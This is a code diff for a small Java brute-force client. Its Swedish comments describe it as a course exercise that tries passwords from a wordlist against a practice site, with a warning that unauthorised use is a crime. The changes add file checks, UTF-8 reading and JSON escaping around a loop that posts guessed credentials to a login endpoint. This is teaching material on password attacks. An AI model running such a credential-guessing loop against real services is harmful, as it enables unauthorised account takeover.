@@ -2,12 +2,14 @@ package se.apiva;
 
 import java.io.*;
 import java.net.HttpURLConnection;
-import java.net.URL;
+import java.net.URI;
 import java.nio.charset.StandardCharsets;
 
 /**
- * Hello world!
+ * Enkel brute force-klient för övningen "Knäcka lösenord".
+ * Testar lösenorden i passwords.txt ett i taget mot kursens HackMeSite.
  *
+ * Använd bara mot system du har tillstånd att testa - annars är det dataintrång (BrB 4 kap. 9 c §).
  */
 public class App 
 {
@@ -23,7 +25,12 @@ public class App
                 .getClassLoader()
                 .getResourceAsStream(passwordFile);
 
-        try (BufferedReader br = new BufferedReader(new InputStreamReader(inputStream))) {
+        if (inputStream == null) {
+            System.err.println("Hittar inte " + passwordFile + " - lägg filen i src/main/resources.");
+            return;
+        }
+
+        try (BufferedReader br = new BufferedReader(new InputStreamReader(inputStream, StandardCharsets.UTF_8))) {
             String password;
             while ((password = br.readLine()) != null) {
                 sendLoginRequest(USERNAME, password.trim()); // Send a login request
@@ -42,8 +49,7 @@ public class App
     private static void sendLoginRequest(String username, String password) {
         try {
             // Create a connection for the target service
-            URL url = new URL(TARGET_URL);
-            HttpURLConnection connection = (HttpURLConnection) url.openConnection();
+            HttpURLConnection connection = (HttpURLConnection) URI.create(TARGET_URL).toURL().openConnection();
             connection.setRequestMethod("POST");
             connection.setRequestProperty("Content-Type", "application/json");
             connection.setDoOutput(true);
@@ -55,8 +61,9 @@ public class App
                         "password": "PASSWORD"
                      }
                     """;
-            postData = postData.replace("USERNAME", username);
-            postData = postData.replace("PASSWORD", password);
+            // Escapa så att lösenord med " eller \ inte ger trasig JSON (JSON-injektion)
+            postData = postData.replace("USERNAME", escapeJson(username));
+            postData = postData.replace("PASSWORD", escapeJson(password));
 
             // Send the request
             try (OutputStream os = connection.getOutputStream()) {
@@ -94,5 +101,31 @@ public class App
             }
             return response.toString();
         }
+    }
+
+    /**
+     * Escapar tecken som har särskild betydelse i en JSON-sträng.
+     * @param value Värdet som ska in i JSON
+     * @return Ett värde som är säkert att lägga mellan citattecken i JSON
+     */
+    private static String escapeJson(String value) {
+        StringBuilder sb = new StringBuilder();
+        for (char c : value.toCharArray()) {
+            switch (c) {
+                case '"' -> sb.append("\\\"");
+                case '\\' -> sb.append("\\\\");
+                case '\n' -> sb.append("\\n");
+                case '\r' -> sb.append("\\r");
+                case '\t' -> sb.append("\\t");
+                default -> {
+                    if (c < 0x20) {
+                        sb.append(String.format("\\u%04x", (int) c));
+                    } else {
+                        sb.append(c);
+                    }
+                }
+            }
+        }
+        return sb.toString();
     }
 }
